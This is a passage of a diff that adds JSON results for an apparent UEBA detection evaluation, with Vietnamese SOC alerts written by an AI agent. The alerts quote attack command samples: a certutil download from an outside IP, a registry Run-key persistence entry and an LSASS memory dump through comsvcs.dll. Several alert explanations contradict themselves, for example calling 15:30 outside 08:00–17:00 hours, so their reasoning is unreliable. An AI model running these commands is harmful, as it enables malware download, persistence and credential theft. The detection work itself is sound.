lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 02:15:00 ngày 11/11/2026, hệ thống ghi nhận 2 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (02:15 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Gom và nén dữ liệu vào thư mục tạm (Data Staging / Collection); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.65 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: robocopy.exe, tar.exe; Chuỗi tiến trình bất thường: wmiprvse.exe -> robocopy.exe, wmiprvse.exe -> tar.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 02:15:00 ngày 11/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    },
+    {
+      "case_id": "case-08-attack-greyzone-in-hours-certutil-lolbin",
+      "technique_id": "T1105",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1105` — Lệch chuẩn hành vi người dùng (Context Deviation)\n- **Chiến thuật**: Điều khiển từ xa (Command and Control)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 15:30:00 ngày 11/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (15:30 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `certutil.exe -urlcache -split -f http://198.51.100.7/update.cab C:\\Users\\Public\\`...). Hành vi này trùng khớp với chiến thuật **Điều khiển từ xa (Command and Control)** (kỹ thuật **T1105**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 15:30:00 ngày 11/11/2026, hệ thống ghi nhận 1 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (15:30 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Tải tệp từ bên ngoài qua công cụ hệ thống LOLBin (certutil / urlcache); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.63 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: certutil.exe; Chuỗi tiến trình bất thường: cmd.exe -> certutil.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 15:30:00 ngày 11/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    },
+    {
+      "case_id": "case-09-attack-killchain-discovery-to-registry-run",
+      "technique_id": "T1547.001",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [CRITICAL] Điểm Lệch Chuẩn 100/100\n- **Đối tượng (User, Host)**: `user_vanphong` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1547.001` — Lệch chuẩn hành vi người dùng (Context Deviation)\n- **Chiến thuật**: Duy trì truy cập / Cắm chốt (Persistence)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản `user_vanphong` trên máy trạm `DESKTOP-3K305I1` trong 5 ngày lịch sử hoàn toàn là nhân sự văn phòng bình thường, chỉ mở tài liệu Office và duyệt web trong giờ hành chính (08:00–17:00), chưa từng có tiền lệ sử dụng công cụ dòng lệnh hệ thống. Tuy nhiên, vào thời điểm 01:40:00 ngày 11/11/2026, tài khoản này bất ngờ thực thi hoạt động trái khung giờ lịch sử (01:40 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong) (chuỗi lệnh: `reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDriveSync /`...). Hành vi này trùng khớp với chiến thuật **Duy trì truy cập / Cắm chốt (Persistence)** (kỹ thuật **T1547.001**), cho thấy dấu hiệu tài khoản đã bị kẻ tấn công chiếm quyền điều khiển (Account Takeover) hoặc mã độc cắm chốt nằm vùng thực thi ngầm.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_vanphong` có vai trò nhân viên văn phòng. Trong 5 ngày qua chỉ hoạt động trong khung giờ 08:00–17:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `winword.exe, excel.exe, chrome.exe, explorer.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 0.0% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 01:40:00 ngày 11/11/2026, hệ thống ghi nhận 2 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (01:40 ngoài giờ chuẩn 08:00–17:00 của user user_vanphong); Cài đặt khóa khởi động cùng Windows (Registry Run Key Persistence); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.92 bits/char ≥ 4.35); Tiến trình mới chưa từng có trong lịch sử user văn phòng: reg.exe; Chuỗi tiến trình bất thường: cmd.exe -> reg.exe.\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_vanphong` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 01:40:00 ngày 11/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    },
+    {
+      "case_id": "case-10-attack-single-event-log-clear",
+      "technique_id": "T1070.001",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [MEDIUM] Điểm Lệch Chuẩn 50/100\n- **Đối tượng (User, Host)**: `user_dev` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1070.001` — Lệch chuẩn hành vi người dùng (Context Deviation)\n- **Chiến thuật**: Vượt mặt phòng thủ / Xóa dấu vết (Defense Evasion)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản kỹ thuật `user_dev` trên máy `DESKTOP-3K305I1` có thói quen lập trình thường xuyên. Mặc dù các công cụ dòng lệnh không phải là xa lạ với developer, nhưng sự kiện lần này có điểm lệch bất thường: Hoạt động trái khung giờ lịch sử (10:30 ngoài giờ chuẩn 09:00–19:00 của user user_dev); Sự kiện đơn lẻ can thiệp nhật ký kiểm toán (EventID 1102). Mô hình UEBA phân biệt rõ đây không phải là tác vụ build/deploy bình thường mà có dấu hiệu lạm dụng công cụ hợp pháp (Living-off-the-Land) theo kỹ thuật **T1070.001**.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_dev` có vai trò lập trình viên / dev. Trong 5 ngày qua chỉ hoạt động trong khung giờ 09:00–19:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `powershell.exe, cmd.exe, tasklist.exe, ipconfig.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 83.3% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 10:30:00 ngày 11/11/2026, hệ thống ghi nhận 1 sự kiện Windows liên tiếp. Lý do cảnh báo: Hoạt động trái khung giờ lịch sử (10:30 ngoài giờ chuẩn 09:00–19:00 của user user_dev); Sự kiện đơn lẻ can thiệp nhật ký kiểm toán (EventID 1102).\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_dev` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 10:30:00 ngày 11/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    },
+    {
+      "case_id": "case-11-attack-dev-in-hours-lsass-dump",
+      "technique_id": "T1003.001",
+      "explanation_markdown": "### 🛡️ CẢNH BÁO BẤT THƯỜNG UEBA: [LOW] Điểm Lệch Chuẩn 40/100\n- **Đối tượng (User, Host)**: `user_dev` trên máy `DESKTOP-3K305I1`\n- **Kỹ thuật MITRE ATT&CK**: `T1003.001` — Lệch chuẩn hành vi người dùng (Context Deviation)\n- **Chiến thuật**: Chiếm đoạt thông tin xác thực (Credential Access)\n\n#### 1. Lời Giải Thích Ngữ Cảnh Từ AI Agent:\n> Tài khoản kỹ thuật `user_dev` trên máy `DESKTOP-3K305I1` có thói quen lập trình thường xuyên. Mặc dù các công cụ dòng lệnh không phải là xa lạ với developer, nhưng sự kiện lần này có điểm lệch bất thường: Dấu hiệu truy cập bộ nhớ tiến trình nhạy cảm (cần đối chiếu chữ ký Critical); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.75 bits/char ≥ 4.35) (chuỗi lệnh: `rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Temp\\lsass.dmp ful`...). Mô hình UEBA phân biệt rõ đây không phải là tác vụ build/deploy bình thường mà có dấu hiệu lạm dụng công cụ hợp pháp (Living-off-the-Land) theo kỹ thuật **T1003.001**.\n\n#### 2. Đối Chiếu Hồ Sơ Lịch Sử & Hành Vi Quan Sát:\n- **Thói quen lịch sử**: Tài khoản `user_dev` có vai trò lập trình viên / dev. Trong 5 ngày qua chỉ hoạt động trong khung giờ 09:00–19:00 các ngày làm việc, chủ yếu sử dụng các ứng dụng `powershell.exe, cmd.exe, tasklist.exe, ipconfig.exe`. Tỷ lệ dùng công cụ dòng lệnh quản trị chỉ chiếm 83.3% tổng số sự kiện.\n- **Hành vi vừa diễn ra**: Vào lúc 15:00:00 ngày 11/11/2026, hệ thống ghi nhận 1 sự kiện Windows liên tiếp. Lý do cảnh báo: Dấu hiệu truy cập bộ nhớ tiến trình nhạy cảm (cần đối chiếu chữ ký Critical); Độ ngẫu nhiên dòng lệnh cao bất thường (Shannon Entropy H=4.75 bits/char ≥ 4.35).\n\n#### 3. Khuyến Nghị Hành Động (SOC Recommendations):\n- [ ] Khóa tạm thời phiên đăng nhập của tài khoản `user_dev` và yêu cầu xác thực lại đa yếu tố (MFA).\n- [ ] Cô lập máy trạm `DESKTOP-3K305I1` khỏi dải mạng nội bộ nếu phát hiện tiến trình lạ vẫn đang duy trì kết nối.\n- [ ] Kiểm tra lại toàn bộ Scheduled Tasks và dịch vụ khởi động tự động vừa được đăng ký gần nhất.\n- [ ] Trích xuất bộ EVTX trong khung giờ 15:00:00 ngày 11/11/2026 để đối chiếu pháp chứng số chuyên sâu."
+    }
+  ],
+  "real_f1": null,
+  "real_handoff_evaluation": null
 }
